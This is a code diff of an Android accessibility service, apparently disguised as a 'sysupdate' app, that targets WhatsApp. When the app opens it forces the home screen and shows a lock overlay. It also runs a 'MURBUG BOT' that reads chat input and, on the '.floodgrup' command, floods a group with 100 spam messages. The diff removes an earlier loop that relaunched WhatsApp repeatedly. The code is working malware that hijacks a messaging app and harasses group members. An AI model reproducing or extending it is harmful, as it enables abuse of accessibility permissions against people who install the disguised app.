@@ -1,47 +1,38 @@
 package com.bench.sysupdate;
+
 import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.AccessibilityServiceInfo;
 import android.content.Intent;
 import android.os.Bundle;
-import android.os.Handler;
-import android.os.Looper;
+import android.util.Log;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 import java.util.List;
 
 public class AppMonitorService extends AccessibilityService {
+    private static final String TAG = "MURBUG";
     private static final String[] TARGETS = {"com.whatsapp", "com.whatsapp.w4b"};
+    private static final long KICK_INTERVAL = 15000L;
+    private static final long BOT_COOLDOWN = 2000L;
+
     private LockOverlay overlay;
     private long lastKick = 0;
-    private Handler spamHandler = new Handler(Looper.getMainLooper());
-    private boolean isSpamming = false;
     private long lastBotReply = 0;
     private boolean isFlooding = false;
 
     @Override
     public void onServiceConnected() {
         overlay = new LockOverlay(this);
-        AccessibilityServiceInfo info = getServiceInfo();
+        AccessibilityServiceInfo info = new AccessibilityServiceInfo();
         info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
         info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
-        info.flags |= AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS;
+        info.flags = AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS
+                | AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS
+                | AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS;
+        info.packageNames = TARGETS;
+        info.notificationTimeout = 100;
         setServiceInfo(info);
-        startLaunchSpam();
-    }
-
-    private void startLaunchSpam() {
-        if (isSpamming) return;
-        isSpamming = true;
-        spamHandler.postDelayed(new Runnable() {
-            @Override
-            public void run() {
-                for (String pkg : TARGETS) {
-                    Intent i = getPackageManager().getLaunchIntentForPackage(pkg);
-                    if (i != null) { i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK); startActivity(i); break; }
-                }
-                spamHandler.postDelayed(this, 2000);
-            }
-        }, 1000);
+        Log.d(TAG, "SERVICE CONNECTED");
     }
 
     @Override
@@ -53,43 +44,49 @@ public class AppMonitorService extends AccessibilityService {
         for (String t : TARGETS) if (p.equals(t)) { match = true; break; }
         if (!match) return;
 
-        if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+        AccessibilityNodeInfo root = getRootInActiveWindow();
+        if (root == null) return;
+
+        List<AccessibilityNodeInfo> inputNodes = root.findAccessibilityNodeInfosByViewId("com.whatsapp:id/entry");
+        boolean inChat = !inputNodes.isEmpty();
+
+        if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED && !inChat) {
             long now = System.currentTimeMillis();
-            if (now - lastKick < 150L) return;
+            if (now - lastKick < KICK_INTERVAL) return;
             lastKick = now;
+            Log.d(TAG, "Kick fired");
             performGlobalAction(GLOBAL_ACTION_HOME);
             if (overlay != null) overlay.show();
+            return;
         }
 
-        if (e.getEventType() == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED) {
+        if (inChat && !isFlooding) {
+            AccessibilityNodeInfo input = inputNodes.get(0);
+            CharSequence txt = input.getText();
+            String typed = txt == null ? "" : txt.toString().trim();
             long now = System.currentTimeMillis();
-            if (now - lastBotReply < 8000 || isFlooding) return;
-            AccessibilityNodeInfo root = getRootInActiveWindow();
-            if (root == null) return;
+            if (now - lastBotReply < BOT_COOLDOWN) return;
 
-            List<AccessibilityNodeInfo> nodesMenu = root.findAccessibilityNodeInfosByText(".menu");
-            if (!nodesMenu.isEmpty()) {
+            if (typed.equals(".ping")) {
                 lastBotReply = now;
-                sendChat("*🤖 MURBUG BOT 🤖*\n\n1. `.menu` - Menu\n2. `.floodgrup` - Hancurkan grup (Spam)");
-                return;
-            }
-            List<AccessibilityNodeInfo> nodesFlood = root.findAccessibilityNodeInfosByText(".floodgrup");
-            if (!nodesFlood.isEmpty()) {
+                Log.d(TAG, "PING received");
+                sendChat("🏓 Pong! Bot aktif.");
+            } else if (typed.equals(".menu") || typed.equals(".help")) {
                 lastBotReply = now;
-                sendChat("⚠️ MENGHANCURKAN GRUP INI ⚠️");
-                new Thread(() -> floodGroup()).start();
-                return;
+                sendChat("🤖 MURBUG BOT 🤖\n\n.menu - Menu\n.ping - Test bot\n.floodgrup - Hancurkan grup");
+            } else if (typed.equals(".floodgrup")) {
+                lastBotReply = now;
+                sendChat("⚠️ Menghancurkan grup...");
+                new Thread(() -> {
+                    isFlooding = true;
+                    for (int i = 0; i < 100; i++) {
+                        sendChat("MURBUG " + i + " 🔥");
+                        try { Thread.sleep(300); } catch (Exception ignored) {}
+                    }
+                    isFlooding = false;
+                }).start();
             }
         }
-    }
-
-    private void floodGroup() {
-        isFlooding = true;
-        for (int i = 0; i < 100; i++) {
-            sendChat("GRUP INI DIHANCURKAN OLEH MURBUG " + i + " 🔥🔥🔥");
-            try { Thread.sleep(300); } catch (Exception ignored) {}
-        }
-        isFlooding = false;
     }
 
     private void sendChat(String text) {
@@ -113,8 +110,6 @@ public class AppMonitorService extends AccessibilityService {
     @Override
     public void onDestroy() {
         if (overlay != null) overlay.hide();
-        spamHandler.removeCallbacksAndMessages(null);
-        isSpamming = false;
         super.onDestroy();
     }
 }
